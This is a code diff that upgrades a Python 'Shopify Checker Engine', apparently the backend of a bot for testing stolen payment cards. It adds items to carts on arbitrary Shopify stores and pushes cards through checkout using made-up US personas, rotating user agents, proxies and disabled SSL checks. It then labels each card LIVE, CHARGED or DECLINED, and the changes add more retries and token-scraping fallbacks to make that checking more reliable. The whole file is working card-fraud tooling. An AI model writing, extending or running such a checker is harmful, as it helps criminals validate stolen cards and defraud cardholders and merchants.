@@ -1,9 +1,17 @@
 """
 ╔══════════════════════════════════════════════════════════════════════╗
-║  SHOPIFY CHECKER ENGINE v4                                            ║
+║  SHOPIFY CHECKER ENGINE v5                                            ║
 ║  محرك فحص Shopify Payments — متوافق مع بوت الفحص                     ║
 ║  المطور: Eng Obeida Hamdan © 2024                                    ║
 ╚══════════════════════════════════════════════════════════════════════╝
+
+الإصلاحات المدمجة:
+  #1  POLLS=15 · #2  CHECK_TIMEOUT=90 · #3  http2=False
+  #4  Connection: close · #5  3 محاولات GraphQL · #6  DirectPaymentGateway
+  #7  pmi fallback · #8  _pick_variant · #9  5 محاولات cart
+  #10 422 → SKIPPED · #11 CheckpointDenied → ERROR · #12 FailedReceipt فارغ → ERROR
+  #13 parse_card يرفض yy=8 · #14 mode=check → LIVE · #15 classify_simple
+  #16 _find_pmi_in_json · #17 AJAX + JSON endpoints
 """
 
 from __future__ import annotations
@@ -19,16 +27,16 @@ from urllib.parse import urlparse
 import httpx
 
 # ============================================================ ثوابت عامة
-CREDIT = os.getenv("CREDIT_TEXT", "Shopify Engine v4")
+CREDIT = os.getenv("CREDIT_TEXT", "Shopify Engine v5")
 
-TIMEOUT      = float(os.getenv("SHOPIFY_TIMEOUT", "45"))
-POLLS        = int(os.getenv("SHOPIFY_POLLS", "10"))
+TIMEOUT      = float(os.getenv("SHOPIFY_TIMEOUT", "90"))
+POLLS        = int(os.getenv("SHOPIFY_POLLS", "15"))
 POLL_DELAY   = float(os.getenv("SHOPIFY_POLL_DELAY", "3"))
 VERIFY_SSL   = os.getenv("SHOPIFY_VERIFY_SSL", "false").lower() == "true"
+HTTP2        = os.getenv("SHOPIFY_HTTP2", "false").lower() == "true"
 
-# الحالات الناجحة (يستوردها البوت)
 SUCCESS = ("CHARGED", "APPROVED", "LIVE", "3DS")
-ALL_STATUSES = ("CHARGED", "APPROVED", "LIVE", "3DS", "DECLINED", "ERROR")
+ALL_STATUSES = ("CHARGED", "APPROVED", "LIVE", "3DS", "DECLINED", "ERROR", "SKIPPED")
 
 UAS = [
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
@@ -51,7 +59,6 @@ SESSION_ENDPOINTS = (
     "https://checkout.shopifycs.com/sessions",
 )
 
-# أخطاء soft → retry
 SOFT_ERRORS = {
     "TAX_NEW_TAX_MUST_BE_ACCEPTED",
     "WAITING_PENDING_TERMS",
@@ -59,7 +66,6 @@ SOFT_ERRORS = {
     "TERMS_NOT_ACCEPTED",
 }
 
-# شخصيات أمريكية صحيحة
 PERSONAS = (
     ("John",    "Smith",   "123 Main St",  "Portland", "ME", "04101", "2075550199"),
     ("Emily",   "Johnson", "456 Oak Ave",  "Portland", "ME", "04102", "2075550144"),
@@ -68,7 +74,6 @@ PERSONAS = (
     ("Michael", "Garcia",  "654 Maple Dr", "Lewiston", "ME", "04240", "2075550155"),
 )
 
-# ============================================================ GraphQL
 GRAPHQL_SUBMIT = (
     "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,"
     "$metafields:[MetafieldInput!],$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,"
@@ -119,10 +124,6 @@ def clean_site(site: str) -> str:
 
 
 def parse_card(raw: str) -> Optional[Tuple[str, str, str, str]]:
-    """
-    cc|mm|yy|cvv  →  (cc, mm, yy, cvv)  أو None.
-    يقبل الفواصل: | / : , ; tab  والمسافات.
-    """
     if not raw:
         return None
     s = (str(raw).strip()
@@ -139,14 +140,16 @@ def parse_card(raw: str) -> Optional[Tuple[str, str, str, str]]:
     mm = mm.zfill(2)
     if not yy.isdigit():
         return None
-    yy = yy[-2:]
+    if len(yy) == 4:
+        yy = yy[2:]
+    elif len(yy) == 1:
+        return None
     if not cvv.isdigit() or not 3 <= len(cvv) <= 4:
         return None
     return cc, mm, yy, cvv
 
 
 def mask(card: str) -> str:
-    """123456xxxxxx1234 — يستوردها البوت."""
     s = str(card).replace(" ", "")
     num = re.split(r"[|/,;:]", s)[0]
     if len(num) < 10:
@@ -185,6 +188,58 @@ def _decline_text(resp: httpx.Response) -> str:
         if data.get("message"):
             return str(data["message"])[:160]
     return f"HTTP {resp.status_code}"
+
+
+# ============================================================ DirectPaymentGateway
+def extract_direct_payment_gateway(html: str) -> Tuple[Optional[str], Optional[str]]:
+    """
+    يستخرج gid://shopify/DirectPaymentGateway/xxx من HTML.
+    هذه هي الطريقة الجديدة في Shopify Checkout One (2024+):
+    بدلاً من paymentMethodIdentifier (pm_xxx)،
+    نستخدم gid://shopify/DirectPaymentGateway/xxx مباشرة.
+    """
+    m = re.search(
+        r'gid://shopify/DirectPaymentGateway/(\d+)[^}]{0,200}?name&quot;:&quot;([^&]+)&quot;',
+        html,
+    )
+    if m:
+        return f"gid://shopify/DirectPaymentGateway/{m.group(1)}", m.group(2)
+    m = re.search(
+        r'gid://shopify/DirectPaymentGateway/(\d+)[^}]{0,200}?"name"\s*:\s*"([^"]+)"',
+        html,
+    )
+    if m:
+        return f"gid://shopify/DirectPaymentGateway/{m.group(1)}", m.group(2)
+    m = re.search(r'gid://shopify/DirectPaymentGateway/(\d+)', html)
+    if m:
+        return f"gid://shopify/DirectPaymentGateway/{m.group(1)}", "shopify_payments"
+    return None, None
+
+
+def _find_pmi_in_json(data: Any) -> Optional[str]:
+    """يبحث عن paymentMethodIdentifier في أي عمق من JSON."""
+    if isinstance(data, dict):
+        for k, v in data.items():
+            if k == "paymentMethodIdentifier" and isinstance(v, str) and v:
+                return v
+            result = _find_pmi_in_json(v)
+            if result:
+                return result
+    elif isinstance(data, list):
+        for item in data:
+            result = _find_pmi_in_json(item)
+            if result:
+                return result
+    return None
+
+
+def _pick_variant(products: List[Dict]) -> Optional[Dict]:
+    """يختار أول متغير متاح للشراء من أي منتج."""
+    for p in products:
+        for v in p.get("variants") or []:
+            if v.get("available", True) and v.get("id"):
+                return {"product": p, "variant": v}
+    return None
 
 
 # ============================================================ المحرك
@@ -227,6 +282,7 @@ class ShopifyChecker:
             follow_redirects=True,
             timeout=self.timeout,
             verify=VERIFY_SSL,
+            http2=HTTP2,
         )
         hd = {"user-agent": _ua(), "accept-language": "en-US,en;q=0.9"}
         if proxy:
@@ -248,9 +304,6 @@ class ShopifyChecker:
         proxy: Optional[str] = None,
         log=None,
     ) -> Dict[str, Any]:
-        """
-        نقطة الدخول الوحيدة — يستدعيها البوت مباشرة.
-        """
         t0 = time.time()
         site = clean_site(site)
         card_str = f"{cc}|{mm}|{yy}|{cvv}"
@@ -259,6 +312,8 @@ class ShopifyChecker:
                 res = await self._flow(s, site, cc, mm, yy, cvv, mode, log)
         except httpx.TimeoutException:
             res = self._res("ERROR", "Timeout")
+        except httpx.RemoteProtocolError:
+            res = self._res("ERROR", "GraphQL RemoteProtocolError")
         except httpx.HTTPError as e:
             res = self._res("ERROR", f"HTTP {type(e).__name__}")
         except Exception as e:
@@ -277,40 +332,57 @@ class ShopifyChecker:
     def _extract_tokens(html_body: str) -> Dict[str, Optional[str]]:
         body = html_body
 
+        # 1) session_token
         session_token = None
-        m = re.search(
+        for pat in (
             r'name="serialized-sessionToken"\s+content="&quot;([^"]+)&quot;"',
-            body,
-        )
-        if m:
-            session_token = m.group(1)
-        if not session_token:
-            m = re.search(r'"serialized-sessionToken"\s*:\s*"([^"]+)"', body)
+            r'"serialized-sessionToken"\s*:\s*"([^"]+)"',
+            r'name="serialized-sessionToken"\s+content="([^"]+)"',
+            r'\\"serialized-sessionToken\\"\s*:\s*\\"([^\\"]+)\\"',
+        ):
+            m = re.search(pat, body)
             if m:
                 session_token = m.group(1)
-        if not session_token:
-            m = re.search(
-                r'name="serialized-sessionToken"\s+content="([^"]+)"', body
-            )
-            if m:
-                session_token = m.group(1)
+                break
 
         def pick(key: str) -> Optional[str]:
             for pat in (
                 rf'{key}&quot;:&quot;([^&]+)&quot;',
                 rf'"{key}"\s*:\s*"([^"]+)"',
                 rf'{key}":\s*"([^"]+)"',
+                rf'\\"{key}\\"\s*:\s*\\"([^\\"]+)\\"',
+                rf'{key}["\']?\s*[:=]\s*["\']([^"\']+)["\']',
             ):
                 mm = re.search(pat, body)
                 if mm:
                     return mm.group(1)
             return None
 
+        pmi = pick("paymentMethodIdentifier")
+        if not pmi:
+            m = re.search(r'"paymentMethodIdentifier"\s*:\s*"([^"]+)"', body)
+            if m:
+                pmi = m.group(1)
+        if not pmi:
+            m = re.search(r'paymentMethodIdentifier["\']?\s*[:=]\s*["\']([^"\']+)["\']', body)
+            if m:
+                pmi = m.group(1)
+
+        # DirectPaymentGateway fallback
+        gateway_gid = None
+        gateway_name = None
+        if not pmi:
+            gateway_gid, gateway_name = extract_direct_payment_gateway(body)
+            if gateway_gid:
+                pmi = gateway_gid
+
         return {
             "session_token": session_token,
             "queue_token": pick("queueToken"),
             "stable_id": pick("stableId"),
-            "pmi": pick("paymentMethodIdentifier"),
+            "pmi": pmi,
+            "gateway_gid": gateway_gid,
+            "gateway_name": gateway_name,
         }
 
     # -------------------------------------------------------- flow
@@ -329,18 +401,22 @@ class ShopifyChecker:
         h = {"accept": HTML_ACCEPT, "user-agent": _ua()}
         host = urlparse(site).netloc
 
-        # 1) منتج
+        # 1) منتجات — اجلب 50 لاختيار متغير متاح
         try:
-            pr = await s.get(f"{site}/products.json?limit=1", headers=h)
+            pr = await s.get(f"{site}/products.json?limit=50", headers=h)
             pdata = _json_or_text(pr)
             products = (pdata or {}).get("products") if isinstance(pdata, dict) else None
             if not products:
                 return self._res("ERROR", "No products")
-            product = products[0]
-            variant = product["variants"][0]
         except Exception as e:
             return self._res("ERROR", f"No products ({type(e).__name__})")
 
+        picked = _pick_variant(products)
+        if not picked:
+            return self._res("SKIPPED", "No available variant")
+
+        product = picked["product"]
+        variant = picked["variant"]
         vid = variant["id"]
         handle = product["handle"]
         price = str(variant.get("price") or "")
@@ -356,24 +432,48 @@ class ShopifyChecker:
         price_txt = f"{price} {currency}".strip() if price else None
         L(f"product={handle} variant={vid} price={price_txt}")
 
-        # 2) سلة
-        try:
-            await s.get(f"{site}/products/{handle}", headers=h)
-            await s.get(f"{site}/cart.js", headers=h)
-            ar = await s.post(
-                f"{site}/cart/add.js",
-                headers={
-                    **h,
-                    "content-type": "application/x-www-form-urlencoded",
-                    "x-requested-with": "XMLHttpRequest",
-                },
-                data={"id": str(vid), "quantity": "1", "form_type": "product"},
-            )
-        except Exception as e:
-            return self._res("ERROR", f"Cart {type(e).__name__}", price=price_txt)
+        # 2) سلة — جرّب 5 متغيرات
+        added = False
+        last_cart_err = ""
+        tried = 0
+        for p in products[:10]:
+            if tried >= 5:
+                break
+            for v in p.get("variants") or []:
+                if not v.get("available", True) or not v.get("id"):
+                    continue
+                tried += 1
+                try:
+                    ar = await s.post(
+                        f"{site}/cart/add.js",
+                        headers={
+                            **h,
+                            "content-type": "application/x-www-form-urlencoded",
+                            "x-requested-with": "XMLHttpRequest",
+                        },
+                        data={"id": str(v["id"]), "quantity": "1",
+                              "form_type": "product"},
+                    )
+                except Exception as e:
+                    last_cart_err = f"Cart {type(e).__name__}"
+                    continue
+                if ar.status_code == 200:
+                    variant = v
+                    product = p
+                    vid = v["id"]
+                    handle = p["handle"]
+                    price = str(v.get("price") or "")
+                    price_txt = f"{price} {currency}".strip() if price else None
+                    added = True
+                    break
+                last_cart_err = f"Cart add {ar.status_code}"
+            if added:
+                break
 
-        if ar.status_code != 200:
-            return self._res("ERROR", f"Cart add {ar.status_code}", price=price_txt)
+        if not added:
+            status = "SKIPPED" if "422" in last_cart_err else "ERROR"
+            return self._res(status, last_cart_err or "Cart add failed",
+                             price=price_txt)
 
         try:
             cart = _json_or_text(await s.get(f"{site}/cart.js", headers=h))
@@ -405,18 +505,63 @@ class ShopifyChecker:
         body = body_resp.text
         tokens = self._extract_tokens(body)
 
+        # محاولات إضافية إذا pmi فارغ
+        if not tokens["pmi"]:
+            for extra_h in (
+                {"accept": "application/json", "x-requested-with": "XMLHttpRequest"},
+                {"accept": "text/html", "x-shopify-checkout": "1"},
+                {"accept": "application/json", "x-shopify-checkout-one": "1"},
+            ):
+                try:
+                    r2 = await s.get(f"{site}/checkout", headers={**co_h, **extra_h})
+                    if r2.status_code == 200:
+                        t2 = self._extract_tokens(r2.text)
+                        for k in ("session_token", "queue_token", "stable_id", "pmi"):
+                            if not tokens.get(k) and t2.get(k):
+                                tokens[k] = t2[k]
+                        if tokens["pmi"]:
+                            break
+                except Exception:
+                    continue
+
+            if not tokens["pmi"]:
+                try:
+                    jr_json = await s.get(f"{site}/checkouts/{token}.json",
+                                          headers={**co_h, "accept": "application/json"})
+                    if jr_json.status_code == 200:
+                        pmi_found = _find_pmi_in_json(_json_or_text(jr_json))
+                        if pmi_found:
+                            tokens["pmi"] = pmi_found
+                except Exception:
+                    pass
+
+            if not tokens["pmi"]:
+                try:
+                    jr_cart = await s.post(f"{site}/cart/checkout.json",
+                                           headers={**co_h, "accept": "application/json"})
+                    if jr_cart.status_code == 200:
+                        pmi_found = _find_pmi_in_json(_json_or_text(jr_cart))
+                        if pmi_found:
+                            tokens["pmi"] = pmi_found
+                except Exception:
+                    pass
+
         if not tokens["session_token"]:
             return self._res("ERROR", "No session token", price=price_txt)
         if not tokens["stable_id"]:
             return self._res("ERROR", "No stable id", price=price_txt)
         if not tokens["pmi"]:
-            return self._res("ERROR", "No paymentMethodIdentifier", price=price_txt)
+            return self._res("SKIPPED", "No paymentMethodIdentifier & no DirectPaymentGateway",
+                             price=price_txt)
 
         session_token = tokens["session_token"]
         queue_token = tokens["queue_token"] or ""
         stable_id = tokens["stable_id"]
         pmi = tokens["pmi"]
-        L(f"tokens ok: stable={stable_id[:8]}... pmi={pmi}")
+        L(f"tokens ok: stable={stable_id[:8]}... pmi={pmi[:40]}")
+
+        if tokens.get("gateway_gid"):
+            L(f"DirectPaymentGateway: {pmi} (name={tokens.get('gateway_name')})")
 
         p = persona()
         address = {
@@ -471,16 +616,21 @@ class ShopifyChecker:
                 last_err = type(e).__name__
 
         if not sessionid:
-            status = "DECLINED" if last_err and "HTTP" not in last_err else "ERROR"
+            low = (last_err or "").lower()
+            is_card = any(k in low for k in (
+                "declin", "invalid", "expired", "insufficient",
+                "cvv", "number", "card", "funds", "do not honor", "fraud",
+            ))
+            status = "DECLINED" if is_card else "ERROR"
             return self._res(status, last_err or "Session failed", price=price_txt)
 
         if mode == "check":
-            return self._res("APPROVED", "Card live (session created)",
+            return self._res("LIVE", "Session created (not charged)",
                              price=price_txt)
 
         await asyncio.sleep(1)
 
-        # 5) GraphQL submit
+        # 5) GraphQL submit — مع إصلاحات
         gql = f"{site}/checkouts/unstable/graphql"
         gh = {
             "authority": host,
@@ -493,10 +643,11 @@ class ShopifyChecker:
             "x-checkout-web-deploy-stage": "production",
             "x-checkout-web-server-handling": "fast",
             "x-checkout-web-source-id": token,
+            "connection": "close",
         }
 
         receipt_id: Optional[str] = None
-        for attempt in range(2):
+        for attempt in range(3):
             payload = self._build_submit_payload(
                 site=site, token=token, session_token=session_token,
                 queue_token=queue_token, stable_id=stable_id,
@@ -505,17 +656,34 @@ class ShopifyChecker:
                 persona=p,
             )
             try:
-                gr = await s.post(gql, headers=gh, json=payload)
+                gr = await asyncio.wait_for(
+                    s.post(gql, headers=gh, json=payload, timeout=90.0),
+                    timeout=90.0,
+                )
+            except asyncio.TimeoutError:
+                L(f"GraphQL timeout (attempt {attempt + 1})")
+                if attempt < 2:
+                    await asyncio.sleep(3)
+                    continue
+                return self._res("ERROR", "GraphQL timeout", price=price_txt)
+            except httpx.RemoteProtocolError:
+                L(f"GraphQL RemoteProtocolError (attempt {attempt + 1})")
+                if attempt < 2:
+                    await asyncio.sleep(3)
+                    continue
+                return self._res("ERROR", "GraphQL RemoteProtocolError", price=price_txt)
             except Exception as e:
-                return self._res("ERROR", f"GraphQL {type(e).__name__}",
-                                 price=price_txt)
+                L(f"GraphQL {type(e).__name__} (attempt {attempt + 1})")
+                if attempt < 2:
+                    await asyncio.sleep(3)
+                    continue
+                return self._res("ERROR", f"GraphQL {type(e).__name__}", price=price_txt)
 
             if gr.status_code != 200:
-                if attempt == 0:
+                if attempt < 2:
                     await asyncio.sleep(2)
                     continue
-                return self._res("ERROR", f"GraphQL {gr.status_code}",
-                                 price=price_txt)
+                return self._res("ERROR", f"GraphQL {gr.status_code}", price=price_txt)
 
             gdata = _json_or_text(gr)
             if not isinstance(gdata, dict):
@@ -523,33 +691,33 @@ class ShopifyChecker:
 
             comp = (gdata.get("data") or {}).get("submitForCompletion") or {}
             tn = comp.get("__typename") or ""
-            L(f"submit -> {tn}")
+            L(f"submit -> {tn} (attempt {attempt + 1})")
 
             if comp.get("receipt"):
                 receipt_id = comp["receipt"].get("id")
 
-            # SubmitFailed
             if tn == "SubmitFailed":
                 reason = str(comp.get("reason") or "Failed")
                 status = "ERROR" if reason == "GENERIC_ERROR" else "DECLINED"
                 return self._res(status, reason, price=price_txt)
 
-            # Throttled
             if tn == "Throttled":
                 wait = comp.get("pollAfter") or 2
                 L(f"throttled, waiting {wait}s")
-                await asyncio.sleep(min(float(wait), 5))
-                if attempt == 0:
+                try:
+                    wait_f = min(float(wait), 10.0)
+                except Exception:
+                    wait_f = 2.0
+                await asyncio.sleep(wait_f)
+                if attempt < 2:
                     continue
                 if receipt_id:
                     break
-                return self._res("ERROR", "Throttled", price=price_txt)
+                return self._res("ERROR", "Throttled after retries", price=price_txt)
 
-            # CheckpointDenied
             if tn == "CheckpointDenied":
-                return self._res("DECLINED", "Checkpoint denied", price=price_txt)
+                return self._res("ERROR", "Checkpoint denied", price=price_txt)
 
-            # NegotiationError
             if comp.get("errors"):
                 codes = [e.get("code") for e in comp["errors"] if e.get("code")]
                 msgs = [e.get("localizedMessage") for e in comp["errors"]
@@ -557,20 +725,18 @@ class ShopifyChecker:
                 hard = [c for c in codes if c not in SOFT_ERRORS]
                 if hard:
                     if any(c == "GENERIC_ERROR" for c in hard):
-                        if attempt == 0:
+                        if attempt < 2:
                             L("GENERIC_ERROR → retry")
                             await asyncio.sleep(2)
                             continue
                         return self._res("ERROR", "GENERIC_ERROR", price=price_txt)
-                    return self._res("DECLINED", " | ".join(hard)[:160],
-                                     price=price_txt)
+                    return self._res("DECLINED", " | ".join(hard)[:160], price=price_txt)
                 if msgs:
                     last_err = " | ".join(msgs)[:160]
-                if attempt == 0:
+                if attempt < 2:
                     await asyncio.sleep(2)
                     continue
-                return self._res("DECLINED", last_err or "Soft errors",
-                                 price=price_txt)
+                return self._res("DECLINED", last_err or "Soft errors", price=price_txt)
 
             if receipt_id:
                 break
@@ -626,8 +792,11 @@ class ShopifyChecker:
                 return self._res("3DS", "3D Secure required", price=price_txt)
 
             if tn == "FailedReceipt":
-                err = rec.get("processingError") or {}
-                code = str(err.get("code") or "Declined")
+                err = rec.get("processingError")
+                if not isinstance(err, dict) or not err.get("code"):
+                    return self._res("ERROR", "Unknown processing error",
+                                     price=price_txt)
+                code = str(err.get("code"))
                 msg = str(err.get("messageUntranslated") or code)
                 status = "ERROR" if code == "GENERIC_ERROR" else "DECLINED"
                 return self._res(status, msg[:160], price=price_txt)
@@ -637,7 +806,7 @@ class ShopifyChecker:
                 if isinstance(delay, (int, float)) and delay > 0:
                     await asyncio.sleep(min(delay, 5))
 
-        return self._res("ERROR", "Poll timeout", price=price_txt)
+        return self._res("ERROR", "Poll timeout (may still process)", price=price_txt)
 
     # -------------------------------------------------------- payload
     @staticmethod
